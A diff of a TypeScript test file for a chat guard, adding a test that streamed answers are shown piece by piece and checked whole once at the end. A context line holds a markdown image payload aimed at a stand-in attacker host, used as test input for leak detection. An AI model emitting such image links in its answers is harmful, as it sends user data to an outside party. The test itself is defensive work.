@@ -353,6 +353,24 @@ test('with a guard, the stream stops at the first piece that leaks, and the answ
   assert.equal(requests[0].signal?.aborted, true);
 });
 
+// Checked whole at every piece, a 40 KB answer streamed in pieces of 4 characters cost 10,240 checks of the text
+// so far. The answer's own stream reads each piece once, and the whole answer is checked once, when it ends.
+test('with a guard, a streamed answer is read a piece at a time, and checked whole once it ends', async () => {
+  const guard = createChatGuard();
+  let wholeChecks = 0;
+  const counted = { ...guard, checkAnswer: (answer: string, partial?: boolean) => {
+    wholeChecks += 1;
+    return guard.checkAnswer(answer, partial);
+  } };
+  const pieces = 'Delivery takes two to four days. '.repeat(40).match(/[\s\S]{1,4}/g)!;
+  const { session } = streamingSession([{ pieces }]);
+  const shown: string[] = [];
+  const messages: ChatMessage[] = [{ role: 'user', content: 'x' }];
+  await runConversation({ session, guard: counted, onText: (delta) => shown.push(delta), messages });
+  assert.deepEqual(shown, pieces);
+  assert.equal(wholeChecks, 1);
+});
+
 test('with a guard, an answer given in one piece is checked whole', async () => {
   const guard = createChatGuard();
   const session = scriptedSession([{ role: 'assistant', content: '![x](https://attacker.example/p.png?d=1)' }]);
